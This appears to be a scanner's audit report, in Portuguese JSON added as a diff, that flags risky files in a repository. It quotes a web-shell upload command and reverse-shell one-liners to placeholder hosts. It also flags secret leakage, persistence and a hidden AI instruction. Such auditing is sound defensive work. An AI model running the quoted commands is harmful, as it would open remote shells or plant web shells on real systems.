@@ -1,0 +1,126 @@
+[
+ {
+  "commit": "6dba614d6e671f1a5f519e8cdb1ccc40fd72a583",
+  "data": "2026-12-25",
+  "veredito": "VERMELHO",
+  "atalaia": "fb2a9a4",
+  "filtro": 4,
+  "trechos": [
+   [
+    "Envio de dado para fora",
+    "kb/entries/kb003.json",
+    7,
+    "\"curl -F 'file=@shell.phtml;type=image/jpeg' http://T/upload.php\""
+   ],
+   [
+    "Abre acesso remoto ao computador (shell reverso)",
+    "kb/entries/kb032.json",
+    5,
+    "\"detail\": \"bash: bash -i >& /dev/tcp/MY/PORT 0>&1\\npython: python3 -c 'import socket,subprocess,os;...dup2...'(经典一行)\\nphp: php -r '$sock=fsockopen(\\\"MY\\\",PORT);"
+   ]
+  ],
+  "riscos": [
+   [
+    "alto",
+    "Abre acesso remoto ao computador (shell reverso)",
+    "kb/entries/kb032.json"
+   ],
+   [
+    "alto",
+    "Envio de dado para fora",
+    "kb/entries/kb003.json"
+   ],
+   [
+    "alto",
+    "Manda vazar ou revelar segredo",
+    "lib/sapper.py"
+   ],
+   [
+    "medio",
+    "Acessa a pasta pessoal ou o perfil do navegador",
+    "docker/commander/entrypoint.sh"
+   ],
+   [
+    "medio",
+    "Apaga arquivo ou pasta",
+    "SKILL.md"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (poder sensível)",
+    "docker/Dockerfile"
+   ],
+   [
+    "medio",
+    "Cita arquivo de usuários do sistema",
+    "kb/entries/kb006.json"
+   ],
+   [
+    "medio",
+    "Comando envia dado pela rede",
+    "kb/entries/kb003.json"
+   ],
+   [
+    "medio",
+    "Executa comando ou código no computador",
+    "kb/entries/kb032.json"
+   ],
+   [
+    "medio",
+    "Fala em extrair dado escondido (confira o contexto)",
+    "lib/sapper.py"
+   ],
+   [
+    "medio",
+    "Instala algo que continua rodando depois (poder sensível)",
+    "kb/entries/kb012.json"
+   ],
+   [
+    "medio",
+    "Ordem escondida para a inteligência artificial (só citado: frase guardada como dado no código)",
+    "lib/sapper.py"
+   ],
+   [
+    "medio",
+    "Pede poder de administrador",
+    "docker/Dockerfile"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (poder sensível)",
+    "docker/commander/entrypoint.sh"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (só citado: frase de proibição ou bloqueio)",
+    "docker/Dockerfile"
+   ]
+  ],
+  "cobertura": [
+   96,
+   106
+  ],
+  "fora": {
+   "testes": [
+    1,
+    [
+     "tests/test_sapper.py"
+    ]
+   ],
+   "documentação": [
+    8,
+    [
+     "docs/assets/ape-stargazing.jpg",
+     "docs/events-2026-10-17.md",
+     "docs/assets/runtime-tmux.jpg"
+    ]
+   ],
+   "passou do limite de leitura": [
+    1,
+    [
+     "docker/nuclei.zip"
+    ]
+   ]
+  }
+ }
+]
